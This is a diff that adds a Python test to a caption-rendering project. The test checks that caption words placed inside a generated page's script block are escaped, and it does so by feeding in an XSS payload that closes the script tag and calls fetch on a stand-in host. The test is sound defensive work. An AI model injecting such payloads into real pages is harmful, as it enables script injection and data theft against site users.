@@ -200,6 +200,29 @@ def test_ponte_adapta_o_arquivo_sem_rede(tmp_path):
         shutil.rmtree(info["dir"], ignore_errors=True)
 
 
+def test_texto_de_legenda_nunca_vira_codigo_na_pagina(tmp_path):
+    """23/12: a palavra da legenda vai para dentro de um <script>. Ela não pode fechar a marca, em nenhum estilo do registro."""
+    if shutil.which("node") is None:
+        pytest.skip("sem node")
+    mau = "</script><svg/onload=fetch(`//fora.invalid/x`)>"
+    legendas = [b for b, rec in json.loads((HF / "registro.json").read_text())["blocos"].items() if rec["tipo"] == "legenda"]
+    for bloco in legendas:
+        ped = {"bloco": bloco, "formato": {"w": 1080, "h": 1920, "fps": 30}, "escala": 1, "duracao": 2.0,
+               "palavras": [{"p": "Olá", "i": 0.1, "f": 0.5}, {"p": mau, "i": 0.5, "f": 1.0, "chave": True}],
+               "paginas": [[0, 1]], "zona": {"topo": 285, "base": 440, "esquerda": 60, "direita": 120}, "saida": str(tmp_path / "s")}
+        arq = tmp_path / "p.json"
+        arq.write_text(json.dumps(ped, ensure_ascii=False))
+        r = subprocess.run(["node", str(HF / "ponte.cjs"), "--montar", str(arq)], capture_output=True, text=True, cwd=str(KIT))
+        assert r.returncode == 0, (bloco, r.stderr)
+        pasta = pathlib.Path(json.loads(r.stdout.split("HFPROJ ", 1)[1])["dir"])
+        try:
+            html = (pasta / "index.html").read_text()
+            assert "<svg/onload" not in html and "</script><svg" not in html, bloco
+            assert "\\u003c/script>" in html and "Olá" in html, bloco
+        finally:
+            shutil.rmtree(pasta, ignore_errors=True)
+
+
 # ================================================================== registro, provas e linguagens
 def test_registro_e_provas_coerentes():
     reg = json.loads((HF / "registro.json").read_text())
